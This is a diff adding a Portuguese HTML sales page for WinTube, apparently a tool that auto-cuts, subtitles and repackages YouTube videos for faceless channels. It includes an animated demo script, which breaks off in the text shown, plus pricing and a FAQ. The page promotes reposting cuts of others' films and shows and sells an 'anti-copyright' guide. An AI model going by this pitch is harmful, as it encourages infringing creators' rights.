@@ -1,0 +1,400 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>WinTube – Vídeos de canal dark no automático</title>
+<meta name="description" content="Cole o link do YouTube e a WinTube ouve, corta, monta e coloca a legenda. Veja o aplicativo trabalhando por dentro. Pagamento único.">
+<meta name="theme-color" content="#04050a">
+<link rel="icon" href="/pagina3/midia/logo.png">
+<meta property="og:title" content="WinTube – Vídeos de canal dark no automático">
+<meta property="og:description" content="Cole o link do YouTube e veja a WinTube montar o vídeo do seu canal.">
+<meta property="og:image" content="/pagina3/midia/logo.png">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700;800&display=swap" rel="stylesheet">
+<script>
+!function(f,b,e,v,n,t,s)
+{if(f.fbq)return;n=f.fbq=function(){n.callMethod?
+n.callMethod.apply(n,arguments):n.queue.push(arguments)};
+if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
+n.queue=[];t=b.createElement(e);t.async=!0;
+t.src=v;s=b.getElementsByTagName(e)[0];
+s.parentNode.insertBefore(t,s)}(window, document,'script',
+'https://connect.facebook.net/en_US/fbevents.js');
+fbq('init', '1380435710859905');
+fbq('track', 'PageView');
+</script>
+<noscript><img height="1" width="1" style="display:none"
+src="https://www.facebook.com/tr?id=1380435710859905&ev=PageView&noscript=1"
+/></noscript>
+<style>
+:root{--bg:#04050a;--jan:#070911;--pan:#090c16;--lin:#1b2138;--txt:#e9edff;--mut:#8f99bd;--dim:#5f698d;
+  --azul:#4c8df7;--roxo:#9b6bff;--verde:#2fd06b;--amb:#fbbf24;--ciano:#38d0f5;--mono:"JetBrains Mono",ui-monospace,Consolas,monospace}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth;background:var(--bg)}
+body{font-family:var(--mono);color:var(--txt);background:var(--bg);line-height:1.6;overflow-x:hidden;-webkit-font-smoothing:antialiased}
+body::before{content:"";position:fixed;inset:0;z-index:-1;pointer-events:none;
+  background:radial-gradient(circle at 20% 12%,rgba(76,141,247,.13),transparent 38%),radial-gradient(circle at 82% 30%,rgba(155,107,255,.12),transparent 40%),
+  radial-gradient(1px 1px at 12% 22%,#fff9,transparent),radial-gradient(1px 1px at 31% 71%,#fff7,transparent),radial-gradient(1px 1px at 47% 14%,#9bf9,transparent),radial-gradient(1.5px 1.5px at 66% 58%,#fff6,transparent),radial-gradient(1px 1px at 78% 18%,#fff9,transparent),radial-gradient(1px 1px at 91% 80%,#b9f9,transparent),radial-gradient(1px 1px at 8% 88%,#fff7,transparent)}
+img,video{display:block;max-width:100%}
+a{color:inherit}
+.wrap{width:100%;max-width:1080px;margin:0 auto;padding:0 18px}
+.az{color:var(--azul)}.vd{color:var(--verde)}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:10px;padding:16px 26px;border-radius:10px;font:800 16px/1.2 var(--mono);text-decoration:none;color:#fff;background:linear-gradient(100deg,#3b82f6,#7c3aed);border:1px solid transparent;transition:filter .2s,transform .2s}
+.btn:hover{filter:brightness(1.12);transform:translateY(-1px)}
+.btn.sec{background:transparent;border-color:#33406b}
+.btn.vde{background:#16a34a}
+:focus-visible{outline:2px solid var(--ciano);outline-offset:3px}
+
+/* menu */
+.menu{position:sticky;top:0;z-index:20;background:rgba(4,5,10,.88);backdrop-filter:blur(8px);border-bottom:1px solid var(--lin)}
+.menu .wrap{display:flex;align-items:center;gap:26px;height:62px;max-width:1340px}
+.menu img{height:34px;width:auto}
+.menu nav{display:flex;gap:22px;margin-left:auto;font-size:14px}
+.menu nav a{text-decoration:none;color:var(--mut)}.menu nav a:hover{color:#fff}
+.menu .btn{padding:10px 16px;font-size:14px}
+
+/* topo */
+.topo{padding:58px 0 34px}
+.topo h1{font-weight:800;font-size:clamp(32px,6vw,66px);line-height:1.1;letter-spacing:-.04em}
+.topo h1 .l2{display:block;font-size:.56em;letter-spacing:-.03em;line-height:1.3;margin-top:16px}
+#gira{display:inline-block;color:var(--amb)}
+.topo .acoes{display:flex;flex-wrap:wrap;align-items:center;gap:14px;margin-top:28px}
+.topo .nota{color:var(--mut);font-size:14px}
+
+/* ================= JANELA ================= */
+.palco{width:min(1360px,100% - 28px);margin:0 auto}
+.jan{border:1px solid #2a3457;border-radius:14px;background:var(--jan);overflow:hidden;box-shadow:0 0 90px -25px rgba(76,141,247,.55),0 40px 90px -40px #000}
+.barra{display:flex;align-items:center;gap:8px;height:38px;padding:0 14px;border-bottom:1px solid var(--lin);font-size:12.5px;font-weight:700}
+.barra i{width:11px;height:11px;border-radius:50%;background:#ff5f57}.barra i:nth-child(2){background:#febc2e}.barra i:nth-child(3){background:#28c840}
+.barra img{height:18px;width:auto;margin-left:8px}
+.barra span{color:var(--dim);font-weight:500}
+.barra button{margin-left:auto;background:none;border:1px solid var(--lin);border-radius:6px;color:var(--mut);font:600 12px var(--mono);padding:4px 10px;cursor:pointer}
+.barra button:hover{color:#fff;border-color:#44538a}
+.abas{display:flex;border-bottom:1px solid var(--lin);overflow-x:auto;scrollbar-width:none}
+.abas::-webkit-scrollbar{display:none}
+.abas button{flex:none;background:none;border:0;border-right:1px solid var(--lin);border-bottom:2px solid transparent;color:var(--mut);font:600 13px var(--mono);padding:10px 18px;cursor:pointer}
+.abas button[aria-selected=true]{color:#fff;border-bottom-color:var(--azul);background:rgba(76,141,247,.08)}
+.miolo{display:grid;grid-template-columns:158px minmax(0,1.12fr) minmax(0,.94fr) minmax(0,.94fr) 330px;grid-template-rows:1fr 1fr;gap:7px;padding:7px;height:572px}
+.lado{grid-row:1/3;border-right:1px solid var(--lin);margin:-7px 0;padding:14px 8px 12px 6px;font-size:12.5px;display:flex;flex-direction:column}
+.lado h3{font-size:10.5px;letter-spacing:.14em;color:var(--dim);font-weight:600;margin:0 6px 10px}
+.lado p{display:flex;align-items:center;gap:8px;padding:6px;color:var(--mut);border-radius:6px}
+.lado p b{margin-left:auto;font-weight:500;color:var(--dim)}
+.lado p::before{content:"";width:7px;height:7px;border-radius:50%;background:#4b5578;flex:none}
+.lado p.on{color:#fff;background:rgba(76,141,247,.12)}.lado p.on::before{background:var(--verde);box-shadow:0 0 8px var(--verde)}
+.lado .pe{margin-top:auto;border-top:1px solid var(--lin);padding:12px 6px 0;font-size:11.5px;color:var(--dim);line-height:1.5}
+.lado .pe strong{display:block;color:var(--txt);font-size:12.5px}
+.pan{--c:var(--azul);min-width:0;min-height:0;display:flex;flex-direction:column;border:1px solid var(--lin);border-top:2px solid var(--c);border-radius:9px;background:var(--pan);overflow:hidden;transition:box-shadow .3s}
+.pan.at{box-shadow:0 0 0 1px var(--c),0 0 26px -10px var(--c)}
+.pan.alto{grid-row:1/3}
+.cab{display:flex;align-items:center;gap:8px;padding:8px 10px;border-bottom:1px solid var(--lin);font-size:12.5px;font-weight:700}
+.cab::before{content:"";width:7px;height:7px;border-radius:50%;background:#4b5578;flex:none}
+.pan.at .cab::before{background:var(--c);animation:pis 1s infinite}.pan.ok .cab::before{background:var(--verde)}
+.cab .nm{color:var(--c);border:1px solid var(--c);border-radius:5px;padding:1px 8px;white-space:nowrap}
+.cab .st{margin-left:auto;color:var(--mut);font-weight:500;font-size:11.5px;white-space:nowrap}
+.log{flex:1;min-height:0;overflow:hidden;padding:10px 12px;font-size:12.5px;line-height:1.5;display:flex;flex-direction:column;gap:5px;color:#c4cce8}
+.log>div{flex:none;animation:ent .28s ease-out;overflow-wrap:anywhere}
+.log .d{color:var(--dim)}.log .m{color:var(--mut)}.log b{color:#fff}
+.log .eu{background:#141a2e;border-left:2px solid var(--amb);padding:5px 9px;color:#fff}
+.log .n{color:var(--ciano)}.log .no{color:var(--dim);text-decoration:line-through}
+.rod{margin:0 8px 8px;border:1px solid #24407a;border-radius:5px;background:#081021;padding:6px 10px;font-size:12px;color:var(--mut);display:flex;gap:8px;white-space:nowrap;overflow:hidden;position:relative}
+.rod::after{content:"";position:absolute;left:0;bottom:0;height:2px;width:calc(var(--p,0)*1%);background:var(--c);transition:width .25s linear}
+.rod b{color:var(--ciano)}
+.camp{margin:0 10px 10px;border-top:1px solid var(--lin);padding-top:9px;font-size:12.5px;min-height:32px;color:#fff;overflow-wrap:anywhere}
+.camp::before{content:"› ";color:var(--amb)}
+.camp::after{content:"";display:inline-block;width:7px;height:14px;background:var(--azul);vertical-align:-2px;margin-left:2px;animation:pis 1s steps(2) infinite}
+.fit{display:flex;gap:4px;flex-wrap:nowrap}
+.fit img{width:20%;aspect-ratio:16/9;object-fit:cover;border-radius:4px;border:1px solid #2a3457;min-width:0}
+.fit img.x{opacity:.25;filter:grayscale(1)}
+.fils{display:grid;grid-template-columns:repeat(3,1fr);gap:6px}
+.fils figure{font-size:11px;color:var(--mut);text-align:center}
+.fils img{width:100%;aspect-ratio:16/9;object-fit:cover;border-radius:4px;border:1px solid #2a3457;margin-bottom:2px}
+.fils .on img{border-color:var(--amb);box-shadow:0 0 0 1px var(--amb)}.fils .on{color:#fff}
+.linha{display:flex;gap:3px;height:20px}.linha i{border-radius:3px;background:var(--c);opacity:.85}.linha i:nth-child(even){opacity:.5}
+
+/* prévia */
+.prev{grid-row:1/3;grid-column:5;border:1px solid #333d63;border-radius:10px;overflow:hidden;background:#0c1020;display:flex;flex-direction:column;min-width:0}
+.prev .url{display:flex;align-items:center;gap:6px;padding:10px;background:#232a44;font-size:12px}
+.prev .url i{width:7px;height:7px;border-radius:50%;background:#6a759d}
+.prev .url span{flex:1;background:#0c1020;border-radius:20px;padding:4px 12px;margin-left:4px;color:#cfd7f5;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.prev .url em{font-style:normal;color:var(--verde);font-weight:700}
+.pas{display:flex;align-items:center;gap:5px;padding:10px;font-size:11.5px;border-bottom:1px solid var(--lin)}
+.pas u{width:20px;height:20px;border-radius:50%;border:1px solid #3a466f;display:grid;place-items:center;text-decoration:none;color:var(--dim);flex:none}
+.pas u.f{border-color:var(--verde);color:var(--verde)}.pas u.a{background:var(--azul);border-color:var(--azul);color:#fff;font-weight:800}
+.tela{flex:1;min-height:0;display:flex;flex-direction:column;gap:12px;padding:12px;font-size:12.5px;position:relative}
+.tela h4{font-size:19px;line-height:1.25;letter-spacing:-.03em}
+.tela .quadro{position:relative;border-radius:8px;overflow:hidden;border:1px solid #2a3457;aspect-ratio:16/9;background:#000}
+.tela .quadro video,.tela .quadro img{width:100%;height:100%;object-fit:cover}
+.tela .esp{position:absolute;inset:0;display:grid;place-items:center;color:var(--mut);font-size:12.5px;text-align:center;padding:10px;background:repeating-linear-gradient(115deg,#0b1022 0 14px,#0e1429 14px 28px)}
+.pb{height:8px;border-radius:9px;background:#1a2140;overflow:hidden}.pb i{display:block;height:100%;width:calc(var(--p,0)*1%);background:linear-gradient(90deg,var(--azul),var(--roxo));transition:width .25s linear}
+.tela .et{display:flex;justify-content:space-between;color:var(--mut)}.tela .et b{color:#fff}
+.card-t{border:1px solid var(--lin);border-radius:8px;padding:9px 11px;background:#0e1428;animation:ent .3s ease-out}
+.card-t small{display:block;color:var(--dim);font-size:11px}
+.salvar{margin-top:auto;text-align:center;background:var(--verde);color:#04210f;font-weight:800;border-radius:8px;padding:11px;animation:ent .3s ease-out}
+.leg{margin:14px auto 0;text-align:center;font-size:13px;color:var(--mut);max-width:760px;padding:0 10px}
+@keyframes pis{50%{opacity:.25}}
+@keyframes ent{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:none}}
+
+/* seções */
+section{padding:86px 0}
+h2{font-size:clamp(26px,4.4vw,44px);line-height:1.16;letter-spacing:-.04em;font-weight:800;text-wrap:balance}
+.sub{color:var(--mut);margin-top:12px;max-width:62ch}
+.tres{display:grid;gap:18px;margin-top:36px}
+.tres article{border-top:2px solid var(--azul);background:#080b15;padding:22px 20px;border-radius:0 0 10px 10px}
+.tres h3{font-size:19px;margin-bottom:8px}.tres p{color:var(--mut);font-size:15px}
+.tres article:nth-child(2){border-color:var(--roxo)}.tres article:nth-child(3){border-color:var(--verde)}
+.tab{margin-top:34px;border:1px solid var(--lin);border-radius:12px;overflow:hidden}
+.tab div{display:grid;gap:2px;padding:16px 20px;border-bottom:1px solid var(--lin)}.tab div:last-child{border:0}
+.tab b{color:#fff}.tab span{color:var(--mut);font-size:15px}
+.cel{width:min(330px,86vw);margin:34px auto 0;border:8px solid #161b30;border-radius:34px;overflow:hidden;background:#000}
+.cel video{width:100%;aspect-ratio:464/832}
+.faixa{display:flex;gap:14px;overflow-x:auto;margin-top:34px;padding:4px 18px 14px;scroll-snap-type:x mandatory;scrollbar-color:#33406b transparent}
+.faixa img{height:430px;width:auto;border-radius:12px;border:1px solid var(--lin);scroll-snap-align:center;flex:none}
+.ofs{display:grid;gap:26px;margin-top:40px}
+.of{border:1px solid #2a3457;border-radius:14px;background:#080b15;padding:28px 24px;display:flex;flex-direction:column}
+.of.top{border-color:var(--azul);box-shadow:0 0 60px -26px var(--azul)}
+.of h3{font-size:22px}.of ul{list-style:none;margin:18px 0 22px;display:grid;gap:8px;font-size:15px;color:#cfd7f5}
+.of li::before{content:"✓ ";color:var(--verde);font-weight:800}
+.of .pr{margin-top:auto;font-size:52px;font-weight:800;letter-spacing:-.06em;line-height:1.1}
+.of .pr+p{color:var(--mut);font-size:14px;margin-bottom:18px}
+.gar{display:grid;gap:26px;align-items:center;justify-items:center}
+.gar img{width:190px;height:190px}
+details{border-bottom:1px solid var(--lin);padding:18px 4px}summary{cursor:pointer;font-weight:700}details p{color:var(--mut);margin-top:10px;max-width:70ch}
+footer{border-top:1px solid var(--lin);padding:34px 0;color:var(--dim);font-size:13.5px}
+
+@media (min-width:800px){.tres{grid-template-columns:repeat(3,1fr)}.tab div{grid-template-columns:300px 1fr;gap:20px}.ofs{grid-template-columns:1fr 1fr}.gar{grid-template-columns:auto 1fr;justify-items:start}}
+@media (max-width:1180px){.miolo{grid-template-columns:minmax(0,1.1fr) minmax(0,1fr) 300px;grid-template-rows:repeat(4,1fr);height:760px}.lado{display:none}.pan.alto{grid-row:1/5}.prev{grid-row:1/5;grid-column:3}.pan:not(.alto){grid-column:2}}
+@media (max-width:800px){.menu nav{display:none}.menu .btn{margin-left:auto}.topo{padding:36px 0 26px}section{padding:62px 0}
+  .miolo{display:flex;flex-direction:column;height:auto}.prev{order:-1;min-height:430px}.pan.alto{height:300px}.pan:not(.alto){height:196px}.faixa img{height:360px}.of .pr{font-size:44px}}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}html{scroll-behavior:auto}}
+</style>
+</head>
+<body>
+<header class="menu"><div class="wrap">
+  <a href="#inicio" aria-label="WinTube, início"><img src="/pagina3/midia/logo-wintube.png" alt="WinTube" width="847" height="278"></a>
+  <nav aria-label="Seções"><a href="#dentro">Por dentro</a><a href="#funcoes">Funções</a><a href="#alunos">Alunos</a><a href="#duvidas">Dúvidas</a></nav>
+  <a class="btn" href="#oferta">Quero acesso</a>
+</div></header>
+
+<main>
+<div class="topo" id="inicio"><div class="wrap">
+  <h1>Você cola o link de <span id="gira">um filme</span><span class="l2">A WinTube <span class="az">corta, monta e legenda</span> na sua frente.</span></h1>
+  <div class="acoes"><a class="btn" href="#oferta">Quero acessar agora</a><a class="btn sec" href="#funcoes">Ver as funções</a><span class="nota">a partir de <b class="vd">R$ 49,97</b>, pagamento único</span></div>
+</div></div>
+
+<!-- ================= A WINTUBE POR DENTRO ================= -->
+<div class="palco" id="dentro">
+  <div class="jan" role="region" aria-label="Demonstração animada: a WinTube recebendo um link e montando o vídeo">
+    <div class="barra"><i></i><i></i><i></i><img src="/pagina3/midia/logo-wintube.png" alt="" width="847" height="278"><span>studio</span><button id="pausa" type="button" aria-pressed="false">Pausar</button></div>
+    <div class="abas" role="tablist" aria-label="Escolha a demonstração">
+      <button role="tab" type="button" aria-selected="true">cortes de um link</button>
+      <button role="tab" type="button" aria-selected="false">ideias virais</button>
+      <button role="tab" type="button" aria-selected="false">fila de produção</button>
+    </div>
+    <div class="miolo">
+      <aside class="lado" aria-hidden="true"><h3>CANAIS</h3><div id="canais"></div><div class="pe"><strong>No seu aparelho</strong>Os cortes e a montagem rodam no seu celular ou computador.</div></aside>
+      <div class="pan alto" id="p0" style="--c:var(--amb)"><div class="cab"><span class="nm"></span><span class="st"></span></div><div class="log"></div><div class="camp"></div></div>
+      <div class="pan" id="p1" style="--c:var(--ciano)"><div class="cab"><span class="nm"></span><span class="st"></span></div><div class="log"></div><div class="rod"></div></div>
+      <div class="pan" id="p2" style="--c:var(--verde)"><div class="cab"><span class="nm"></span><span class="st"></span></div><div class="log"></div><div class="rod"></div></div>
+      <div class="prev"><div class="url"><i></i><i></i><i></i><span id="url"></span><em>● DEMO</em></div><div class="pas" id="pas"></div><div class="tela" id="tela"></div></div>
+      <div class="pan" id="p3" style="--c:var(--roxo)"><div class="cab"><span class="nm"></span><span class="st"></span></div><div class="log"></div><div class="rod"></div></div>
+      <div class="pan" id="p4" style="--c:var(--azul)"><div class="cab"><span class="nm"></span><span class="st"></span></div><div class="log"></div><div class="rod"></div></div>
+    </div>
+  </div>
+  <p class="leg">Demonstração animada e acelerada das etapas do aplicativo. A tela do app é diferente, e os nomes e números são de exemplo.</p>
+</div>
+
+<section><div class="wrap">
+  <h2>Três passos. O resto é com ela.</h2>
+  <div class="tres">
+    <article><h3>Cole o link</h3><p>Cole o link do YouTube no programa ou no app WiSkills. Ou envie um vídeo que já está no aparelho.</p></article>
+    <article><h3>Escolha o jeito</h3><p>Tipo de canal, filtro, legenda, música, sua marca e a duração. Ou deixe no automático.</p></article>
+    <article><h3>Salve e poste</h3><p>O vídeo sai montado, com opções de capa, título, descrição e tags para colar no YouTube.</p></article>
+  </div>
+  <div class="cel"><video src="/pagina3/midia/como-funciona-v2.mp4" poster="/pagina3/midia/como-funciona-v2.jpg" controls playsinline preload="none" aria-label="A WinTube sendo usada no celular"></video></div>
+</div></section>
+
+<section id="funcoes"><div class="wrap">
+  <h2>O que tem dentro da WinTube</h2>
+  <div class="tab">
+    <div><b>Cortes de um link</b><span>A IA prioriza briga, ação, traição e suspense, e corta cada fala inteira.</span></div>
+    <div><b>Resumo narrado</b><span>Conta a história do vídeo com narração, sem usar a sua voz.</span></div>
+    <div><b>Histórias 2D e 3D</b><span>Você dá o tema, escolhe um roteiro e o vídeo sai animado e narrado.</span></div>
+    <div><b>Ideias virais</b><span>Procura vídeos que foram muito acima da média do próprio canal.</span></div>
+    <div><b>Copiar o jeito de um canal</b><span>Cole o link e ela aprende o formato, o tipo de conteúdo e o ritmo.</span></div>
+    <div><b>Fila de produção</b><span>Coloque vários vídeos, produza um atrás do outro e marque o dia de postar.</span></div>
+    <div><b>Capa e SEO</b><span>Três cenas para a thumbnail, mais título, descrição e tags prontos.</span></div>
+  </div>
+</div></section>
+
+<section id="alunos" style="padding-left:0;padding-right:0"><div class="wrap"><h2>Quem usa, conta</h2><p class="sub">Mensagens de alunos no WhatsApp e no grupo da WiSkills. Arraste para o lado.</p></div>
+  <div class="faixa" tabindex="0" role="region" aria-label="Prints de mensagens de alunos">
+    <img src="/pagina3/midia/feedbacks/resultado-12.jpg" alt="Aluno mostra 193 mil visualizações no grupo" loading="lazy" width="750" height="1334">
+    <img src="/pagina3/midia/feedbacks/resultado-2.jpg" alt="Aluno conta que o canal de edits de filme está crescendo" loading="lazy" width="750" height="1334">
+    <img src="/pagina3/midia/feedbacks/resultado-3.png" alt="Print de receita estimada de um vídeo" loading="lazy" width="445" height="557">
+    <img src="/pagina3/midia/feedbacks/resultado-5.jpg" alt="Mensagem de aluno no grupo" loading="lazy" width="750" height="1334">
+    <img src="/pagina3/midia/feedbacks/resultado-6.jpg" alt="Aluno agradece pelas ferramentas" loading="lazy" width="750" height="1334">
+    <img src="/pagina3/midia/feedbacks/resultado-7.jpg" alt="Aluno elogia as ferramentas" loading="lazy" width="750" height="1334">
+    <img src="/pagina3/midia/feedbacks/resultado-9.jpg" alt="Mensagem de aluno sobre a WinTube" loading="lazy" width="750" height="1334">
+    <img src="/pagina3/midia/feedbacks/resultado-11.jpg" alt="Mensagem de aluno no WhatsApp" loading="lazy" width="750" height="1334">
+  </div>
+</section>
+
+<section id="oferta"><div class="wrap">
+  <h2>Pague uma vez. <span class="vd">Use para sempre.</span></h2>
+  <p class="sub">Sem créditos e sem mensalidade.</p>
+  <div class="ofs">
+    <div class="of top"><h3>WinTube</h3><ul><li>Vídeos ilimitados</li><li>Editor e Assistente com IA</li><li>Treinamento WinTube Academy</li><li>Guia Anti-Direitos Autorais</li><li>Celular e computador</li><li>Suporte no WhatsApp</li></ul>
+      <div class="pr vd">R$ 49,97</div><p>pagamento único</p><a class="btn vde" href="https://checkout.wiven.com.br/checkout/cmuuje9fm0hby01ogug2ifith?offer=L3XAH06">Quero a WinTube</a></div>
+    <div class="of"><h3>Pacote WiSkills, 10 ferramentas</h3><ul><li>WinTube e ClipCash</li><li>Vendas TikTok Shop e WiAfiliados</li><li>StickReel e Carrossel IA</li><li>wiTHUMBVIRAL e WiFive Bordas</li><li>WiCanais e WiVideos Studio</li><li>Treinamento e suporte</li></ul>
+      <div class="pr vd">R$ 97</div><p>pagamento único</p><a class="btn sec" href="https://checkout.wiven.com.br/checkout/cmuols75d01ta01ptdzosu1k2?offer=1DDU3EJ">Quero o pacote completo</a></div>
+  </div>
+</div></section>
+
+<section style="padding-top:20px"><div class="wrap gar"><img src="/pagina3/midia/selo-garantia.png" alt="Selo de 7 dias de garantia" width="440" height="440" loading="lazy"><div><h2>Teste por 7 dias</h2><p class="sub">Se não gostar, peça o reembolso pelo suporte dentro do prazo e devolvemos o seu dinheiro.</p></div></div></section>
+
+<section id="duvidas" style="padding-top:20px"><div class="wrap"><h2>Dúvidas</h2><div style="margin-top:20px">
+  <details><summary>Preciso saber editar?</summary><p>Não. Você escolhe o vídeo e toca em Gerar. Se quiser, dá para ajustar cada corte no painel de edição.</p></details>
+  <details><summary>Dá para colar o link no celular?</summary><p>Sim, usando o app WiSkills no celular. No computador, é com o programa WiSkills aberto. Você também pode enviar um vídeo que já está no aparelho.</p></details>
+  <details><summary>Preciso aparecer ou gravar a voz?</summary><p>Não. Os cortes usam as falas do próprio vídeo, e o resumo sai com narração pronta.</p></details>
+  <details><summary>E os direitos autorais?</summary><p>O acesso inclui o Guia Anti-Direitos Autorais, com cuidados para postar esse tipo de vídeo. A decisão final é sempre da plataforma.</p></details>
+  <details><summary>Tem mensalidade?</summary><p>Não. O pagamento é único.</p></details>
+</div></div></section>
+</main>
+<footer><div class="wrap">© 2026 WinTube · WiSkills. O resultado depende do seu uso e dedicação. Este site não faz parte do YouTube nem do Google. <a href="https://wa.me/5527996880778?text=Ol%C3%A1!%20Tenho%20uma%20d%C3%BAvida%20sobre%20a%20WinTube." target="_blank" rel="noopener">Falar com o suporte</a></div></footer>
+
+<script>
+(() => {
+  const M = '/pagina5/midia/', $ = (s, r = document) => r.querySelector(s)
+  const calmo = matchMedia('(prefers-reduced-motion: reduce)').matches
+  const cenas = (fora = []) => `<div class="fit">${[1, 2, 3, 4, 5].map(n => `<img class="${fora.includes(n) ? 'x' : ''}" src="${M}cena-${n}.jpg" alt="">`).join('')}</div>`
+  const filtro = (nome, css, on) => `<figure class="${on ? 'on' : ''}"><img src="${M}cena-3.jpg" alt="" style="filter:${css}">${nome}</figure>`
+  const linha = a => `<div class="linha">${a.map(x => `<i style="flex:${x}"></i>`).join('')}</div>`
+
+  // Cada cena: painéis [nome, rodapé, início, fim] e falas [segundo, painel, html]. As etapas têm os nomes que o app mostra.
+  const CENAS = [
+    { dur: 27, url: 'prévia do vídeo', canais: [['Cortes de série', 1], ['Mundo anime', 3], ['Novela em corte', 2]],
+      digita: [0.6, 3.2, 'https://youtube.com/watch?v=…'],
+      pans: [['PEDIDO', '', 0, 24], ['TRANSCRIÇÃO', 'todas as falas', 5, 12], ['MELHORES TRECHOS', 'escolha da IA', 9, 15], ['VISUAL', 'filtro e legenda', 14, 19], ['CAPA E SEO', 'pronto para colar', 20, 24]],
+      etapas: [[3.6, 'Entendendo o vídeo'], [5, 'Transcrevendo'], [11, 'Escolhendo trechos'], [14, 'Cortando as cenas'], [16.5, 'Montando o vídeo'], [18.5, 'Colocando a música'], [19.5, 'Legenda e marca']], fim: 21,
+      falas: [
+        [0, 0, '<span class="m">O que você quer criar hoje?</span>'],
+        [3.4, 0, '<div class="eu">youtube.com/watch?v=…</div>'],
+        [3.9, 0, 'Vai abrir: <b>Cortes de um link</b>'], [4.5, 0, '<span class="m">Canal: Cortes de série · 16:9 · 1 min</span>'],
+        [5, 0, '<span class="n">→</span> Ouvindo o vídeo inteiro'], [11, 0, '<span class="vd">✓</span> Todas as falas transcritas'],
+        [11.4, 0, '<span class="n">→</span> Procurando briga, ação, traição e suspense'], [14.2, 0, '<span class="vd">✓</span> 4 trechos escolhidos'],
+        [14.8, 0, '<span class="n">→</span> Cortando sem quebrar nenhuma fala'], [17, 0, '<span class="n">→</span> Montando com filtro Cinema'],
+        [19.5, 0, '<span class="n">→</span> Legenda Amarela viral e a sua marca'], [21, 0, '<span class="vd">✓</span> <b>Vídeo pronto pro YouTube</b>'], [23.6, 0, '<span class="vd">✓</span> Capa, título e tags prontos'],
+        [5.4, 1, '<span class="d">1 · 0:12</span> Eu não vou deixar você.'], [6.4, 1, '<span class="d">2 · 0:54</span> Vamos enfrentar isso juntos.'], [7.4, 1, '<span class="d">3 · 1:05</span> Não se esqueça de curtir…'],
+        [8.4, 1, '<span class="d">4 · 1:13</span> Eu não mereço isso, meu irmão.'], [9.6, 1, '<span class="d">5 · 1:24</span> Foi uma aventura.'], [11.4, 1, '<span class="vd">✓</span> Todas as falas, numeradas'],
+        [9.4, 2, cenas()], [10.6, 2, '<span class="vd">+</span> 0:54 suspense'], [11.6, 2, '<span class="vd">+</span> 1:13 drama'], [12.6, 2, '<span class="no">1:05 pedido de like</span>'], [13.6, 2, cenas([2])], [14.4, 2, linha([5, 3, 7, 5])],
+        [14.4, 3, `<div class="fils">${filtro('Original', 'none')}${filtro('Cinema', 'contrast(1.15) saturate(1.08) sepia(.12)', 1)}${filtro('Frio', 'saturate(1.08) contrast(1.06) hue-rotate(18deg)')}</div>`],
+        [16, 3, 'Faixas pretas de cinema <span class="vd">ligado</span>'], [17.4, 3, 'Legenda <b style="color:#FFD400">Amarela viral</b>'],
+        [20.4, 4, '<span class="m">Capa: 3 cenas do seu vídeo</span>'], [21, 4, `<div class="fils">${[1, 3, 4].map((n, i) => `<figure class="${i === 1 ? 'on' : ''}"><img src="${M}cena-${n}.jpg" alt=""></figure>`).join('')}</div>`], [22.6, 4, '<span class="vd">✓</span> Título, descrição e tags'],
+      ] },
+    { dur: 19, url: 'ideias virais', canais: [['Mundo anime', 3], ['Cortes de série', 1], ['Curiosidades', 4]],
+      digita: [0.6, 2.6, 'nicho: curiosidades'],
+      pans: [['PEDIDO', '', 0, 15], ['BUSCA', 'YouTube', 3, 8], ['COMPARAÇÃO', 'média do canal', 6, 11], ['COPIAR O JEITO', 'molde do canal', 10, 14], ['ROTEIRO', '3 ideias', 13, 16]],
+      etapas: [[3, 'Caçando vídeos'], [6, 'Comparando com a média'], [10, 'Aprendendo o jeito'], [13, 'Montando as ideias']], fim: 16,
+      falas: [
+        [0, 0, '<span class="m">Escreva o nicho e toque em Caçar.</span>'], [2.8, 0, '<div class="eu">curiosidades</div>'], [3.2, 0, '<span class="n">→</span> Procurando no YouTube'],
+        [6, 0, '<span class="n">→</span> Vendo quem foi acima da média do próprio canal'], [10, 0, '<span class="n">→</span> Aprendendo formato e ritmo'], [13, 0, '<span class="n">→</span> Escrevendo 3 roteiros'], [16, 0, '<span class="vd">✓</span> <b>Escolha uma ideia</b>'],
+        [3.4, 1, 'Vídeos do nicho'], [4.6, 1, '<span class="m">Shorts e vídeos deitados</span>'], [6, 1, '<span class="m">No Brasil e na gringa</span>'], [7.8, 1, '<span class="vd">✓</span> Lista pronta'],
+        [6.4, 2, 'Vídeo A <b class="vd">9x</b> a média do canal'], [7.8, 2, 'Vídeo B <b class="vd">6x</b> a média do canal'], [9.2, 2, '<span class="no">Vídeo C 1x</span>'], [10.6, 2, '<span class="vd">✓</span> Os mais fortes primeiro'],
+        [10.4, 3, 'Formato: <b>em pé</b>'], [11.6, 3, 'Tipo: <b>narrado</b>'], [12.8, 3, 'Ritmo: <b>cortes curtos</b>'], [14, 3, '<span class="vd">✓</span> Molde salvo'],
+        [13.4, 4, '1. O lugar mais silencioso do mundo'], [14.4, 4, '2. E se a Terra parasse por 1 segundo?'], [15.4, 4, '3. O animal que não envelhece'],
+      ] },
+    { dur: 20, url: 'produção', canais: [['Novela em corte', 2], ['Mundo anime', 3], ['Cortes de série', 1]],
+      digita: [0.6, 2.4, 'Produzir tudo'],
+      pans: [['PEDIDO', '', 0, 17], ['VÍDEO 1', 'Cortes de série', 3, 9], ['VÍDEO 2', 'Mundo anime', 7, 13], ['VÍDEO 3', 'Novela em corte', 11, 16], ['AGENDA', 'dia e hora', 14, 18]],
+      etapas: [[3, 'Vídeo 1 de 3'], [7, 'Vídeo 2 de 3'], [11, 'Vídeo 3 de 3'], [14, 'Marcando os dias']], fim: 18,
+      falas: [
+        [0, 0, '<span class="m">3 vídeos na produção, um canal cada.</span>'], [2.6, 0, '<div class="eu">▶ Produzir tudo</div>'], [3, 0, '<span class="n">→</span> Um atrás do outro, no jeito de cada canal'],
